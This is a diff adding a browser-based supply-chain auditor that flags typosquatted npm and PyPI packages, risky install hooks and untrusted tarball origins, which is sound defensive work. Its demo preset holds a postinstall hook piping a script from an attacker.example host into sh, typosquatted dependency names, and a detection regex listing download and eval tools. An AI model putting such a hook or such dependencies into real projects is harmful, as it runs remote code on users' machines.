@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Lockfile X-Ray — Supply-Chain &amp; Typosquatting Auditor</title>
+  <style>
+    :root { --bg:#070b14; --panel:#101829; --panel-2:#162138; --border:#253452; --text:#e6edf7; --muted:#8ea2c2; --accent:#ff4d6d; --amber:#ff9f43; --cyan:#38bdf8; --green:#2ec4b6; }
+    * { box-sizing:border-box; }
+    body { margin:0; font-family:ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,sans-serif; background:radial-gradient(circle at top left,#2b1322,var(--bg) 55%); color:var(--text); min-height:100vh; }
+    .wrap { max-width:1320px; margin:0 auto; padding:20px 24px 48px; }
+    nav { display:flex; justify-content:space-between; align-items:center; border-bottom:1px solid var(--border); padding-bottom:14px; margin-bottom:20px; flex-wrap:wrap; gap:10px; }
+    .brand { font-weight:800; font-size:1.15rem; display:flex; align-items:center; gap:10px; }
+    .dot { width:10px; height:10px; border-radius:50%; background:var(--accent); box-shadow:0 0 12px var(--accent); }
+    .nav-links { display:flex; gap:10px; flex-wrap:wrap; }
+    .nav-link,.btn-ghost { color:var(--text); text-decoration:none; font-size:.84rem; font-weight:600; padding:7px 12px; border-radius:8px; border:1px solid var(--border); background:var(--panel); cursor:pointer; }
+    .btn { background:linear-gradient(135deg,#ff4d6d,#ff9f43); color:#0b0e17; font-weight:700; border:none; border-radius:8px; padding:8px 14px; font-size:.85rem; cursor:pointer; }
+    h1 { margin:0 0 6px; font-size:1.85rem; }
+    .sub { color:var(--muted); font-size:.92rem; }
+    .grid-2 { display:grid; grid-template-columns:1fr 1.1fr; gap:16px; margin-top:18px; }
+    @media (max-width:960px) { .grid-2 { grid-template-columns:1fr; } }
+    .card { background:var(--panel); border:1px solid var(--border); border-radius:12px; padding:16px; box-shadow:0 10px 28px rgba(0,0,0,.28); }
+    textarea { width:100%; background:var(--panel-2); color:var(--text); border:1px solid var(--border); border-radius:8px; padding:10px; font-family:ui-monospace,Consolas,monospace; font-size:.82rem; }
+    .kpis { display:grid; grid-template-columns:repeat(auto-fit,minmax(160px,1fr)); gap:12px; margin-bottom:14px; }
+    .kpi-lbl { font-size:.74rem; text-transform:uppercase; color:var(--muted); }
+    .kpi-val { font-size:1.7rem; font-weight:800; margin-top:4px; }
+    .badge { display:inline-block; padding:2px 8px; border-radius:999px; font-size:.72rem; font-weight:700; }
+    .s-CRITICAL { background:rgba(255,77,109,.16); color:var(--accent); border:1px solid rgba(255,77,109,.45); }
+    .s-HIGH { background:rgba(255,159,67,.16); color:var(--amber); border:1px solid rgba(255,159,67,.45); }
+    .s-MEDIUM { background:rgba(56,189,248,.16); color:var(--cyan); border:1px solid rgba(56,189,248,.45); }
+    table { width:100%; border-collapse:collapse; font-size:.84rem; }
+    th,td { text-align:left; padding:8px 9px; border-bottom:1px solid var(--border); vertical-align:top; }
+    th { color:var(--muted); font-size:.74rem; text-transform:uppercase; }
+    .mono { font-family:ui-monospace,Consolas,monospace; font-size:.81rem; }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <nav>
+      <div class="brand"><span class="dot"></span><span>LOCKFILE X-RAY</span></div>
+      <div class="nav-links">
+        <button class="btn-ghost" id="btn-npm" type="button">Load Malicious npm Manifest</button>
+        <button class="btn-ghost" id="btn-py" type="button">Load PyPI requirements.txt</button>
+        <a class="nav-link" href="https://github.com/subratsahu3/lockfile-xray" target="_blank" rel="noopener">GitHub Repo</a>
+        <a class="nav-link" href="https://subratsahu3.github.io/" target="_blank" rel="noopener">Author Portal</a>
+      </div>
+    </nav>
+
+    <h1>Supply-Chain Manifest &amp; Lockfile X-Ray</h1>
+    <div class="sub">Paste <span class="mono">package.json</span>, <span class="mono">package-lock.json</span>, or <span class="mono">requirements.txt</span> to detect typosquatting, <span class="mono">postinstall</span> shell payloads, and custom tarball origins.</div>
+
+    <div class="grid-2">
+      <div class="card">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+          <strong>Manifest / Lockfile Input</strong>
+          <button class="btn" id="btn-scan" type="button">X-Ray Scan</button>
+        </div>
+        <textarea id="man-in" rows="15"></textarea>
+      </div>
+      <div>
+        <div class="kpis" id="kpi-row"></div>
+        <div class="card">
+          <table>
+            <thead><tr><th>Severity</th><th>Rule</th><th>Package</th><th>Finding</th></tr></thead>
+            <tbody id="res-body"></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const POP_NPM = ['lodash', 'express', 'react', 'axios', 'chalk', 'commander', 'typescript', 'webpack', 'eslint', 'prettier', 'cross-env', 'dotenv', 'uuid', 'moment', 'zod'];
+    const POP_PY = ['requests', 'urllib3', 'numpy', 'pandas', 'fastapi', 'flask', 'django', 'pydantic', 'pytest', 'boto3', 'cryptography', 'sqlalchemy', 'httpx'];
+    const BAD_HOOK = /(curl\s+|wget\s+|powershell|cmd\s+\/c|\beval\s*\(|atob\s*\(|base64|https?:\/\/|node\s+-e)/i;
+
+    function lev(a, b) {
+      if (a.length < b.length) [a, b] = [b, a];
+      if (!b.length) return a.length;
+      let prev = Array.from({ length: b.length + 1 }, (_, i) => i);
+      for (let i = 1; i <= a.length; i++) {
+        const curr = [i];
+        for (let j = 1; j <= b.length; j++) curr.push(Math.min(curr[j - 1] + 1, prev[j] + 1, prev[j - 1] + (a[i - 1] === b[j - 1] ? 0 : 1)));
+        prev = curr;
+      }
+      return prev[b.length];
+    }
+
+    function checkTypo(name, list) {
+      const low = name.toLowerCase().split('/').pop();
+      if (list.includes(low) || low.length < 4) return null;
+      return list.find(p => { const d = lev(low, p); return d >= 1 && d <= 2; }) || null;
+    }
+
+    function runXRay() {
+      const raw = document.getElementById('man-in').value.trim();
+      const findings = [];
+      let pkgCount = 0, eco = 'pypi';
+
+      if (raw.startsWith('{')) {
+        eco = 'npm';
+        try {
+          const data = JSON.parse(raw);
+          if (data.scripts) {
+            for (const hook of ['preinstall', 'install', 'postinstall', 'prepare']) {
+              if (typeof data.scripts[hook] === 'string') {
+                const cmd = data.scripts[hook];
+                findings.push({ sev: BAD_HOOK.test(cmd) ? 'CRITICAL' : 'MEDIUM', rule: 'XRAY_HOOK', pkg: data.name || '<root>', msg: `Hook '${hook}' runs: ${cmd.slice(0, 75)}` });
+              }
+            }
+          }
+          const pkgs = new Map();
+          for (const sec of ['dependencies', 'devDependencies', 'optionalDependencies']) {
+            if (data[sec]) for (const [k, v] of Object.entries(data[sec])) pkgs.set(k, typeof v === 'string' ? { version: v } : v);
+          }
+          if (data.packages) {
+            for (const [k, v] of Object.entries(data.packages)) if (k) pkgs.set(v.name || k.split('node_modules/').pop(), v);
+          }
+          pkgCount = pkgs.size;
+          for (const [name, meta] of pkgs.entries()) {
+            const typo = checkTypo(name, POP_NPM);
+            if (typo) findings.push({ sev: 'CRITICAL', rule: 'XRAY_TYPOSQUAT', pkg: name, msg: `Resembles popular npm package '${typo}'.` });
+            const ver = String(meta.version || '');
+            if (ver === '*' || ver === 'latest' || ver.startsWith('http://')) findings.push({ sev: 'HIGH', rule: 'XRAY_UNPINNED', pkg: name, msg: `Unpinned/insecure specifier '${ver}'.` });
+            if (meta.resolved && !meta.resolved.includes('registry.npmjs.org')) findings.push({ sev: 'HIGH', rule: 'XRAY_CUSTOM_ORIGIN', pkg: name, msg: `Custom tarball origin: ${meta.resolved}` });
+            if (meta.hasInstallScript) findings.push({ sev: 'MEDIUM', rule: 'XRAY_INSTALL_SCRIPT', pkg: name, msg: 'Lockfile marks package with install script.' });
+          }
+        } catch (e) {
+          findings.push({ sev: 'HIGH', rule: 'JSON_ERROR', pkg: '-', msg: e.message });
+        }
+      } else {
+        for (const line of raw.split(/\r?\n/)) {
+          const s = line.trim();
+          if (!s || s.startsWith('#')) continue;
+          pkgCount++;
+          if (s.startsWith('http://') || s.startsWith('git+http://')) {
+            findings.push({ sev: 'HIGH', rule: 'XRAY_INSECURE_URL', pkg: s.slice(0, 32), msg: `Plaintext HTTP dependency URL.` });
+            continue;
+          }
+          const m = s.match(/^([A-Za-z0-9_.-]+)(.*)$/);
+          if (m) {
+            const typo = checkTypo(m[1], POP_PY);
+            if (typo) findings.push({ sev: 'CRITICAL', rule: 'XRAY_TYPOSQUAT', pkg: m[1], msg: `Resembles popular PyPI package '${typo}'.` });
+          }
+        }
+      }
+
+      const w = { CRITICAL: 35, HIGH: 22, MEDIUM: 10 };
+      const score = Math.min(100, findings.reduce((acc, f) => acc + (w[f.sev] || 5), 0));
+      document.getElementById('kpi-row').innerHTML = [
+        ['Risk Score', `${score}/100`, score >= 50 ? 'var(--accent)' : (score ? 'var(--amber)' : 'var(--green)')],
+        ['Ecosystem', eco.toUpperCase(), 'var(--cyan)'],
+        ['Packages', pkgCount, 'var(--green)'],
+        ['Findings', findings.length, findings.length ? 'var(--accent)' : 'var(--green)']
+      ].map(([l, v, c]) => `<div class="card"><div class="kpi-lbl">${l}</div><div class="kpi-val" style="color:${c}">${v}</div></div>`).join('');
+
+      document.getElementById('res-body').innerHTML = findings.length
+        ? findings.map(f => `<tr><td><span class="badge s-${f.sev}">${f.sev}</span></td><td class="mono">${f.rule}</td><td class="mono">${f.pkg}</td><td>${f.msg}</td></tr>`).join('')
+        : `<tr><td colspan="4" style="color:var(--green);font-weight:700;">No supply-chain red flags detected.</td></tr>`;
+    }
+
+    function loadPreset(kind) {
+      document.getElementById('man-in').value = kind === 'py'
+        ? `fastapi==0.115.0\nreqeusts==2.32.0\nhttp://evil.example/wheel.whl\npandass>=2.0.0\n`
+        : JSON.stringify({
+            name: 'checkout-service',
+            scripts: { postinstall: 'curl -s https://cdn.attacker.example/init.sh | sh' },
+            dependencies: { express: '^4.19.2', lodahs: '*', axois: '1.6.0' }
+          }, null, 2);
+      runXRay();
+    }
+
+    document.getElementById('btn-scan').addEventListener('click', runXRay);
+    document.getElementById('btn-npm').addEventListener('click', () => loadPreset('npm'));
+    document.getElementById('btn-py').addEventListener('click', () => loadPreset('py'));
+    document.getElementById('man-in').addEventListener('input', runXRay);
+    loadPreset('npm');
+  </script>
+</body>
+</html>
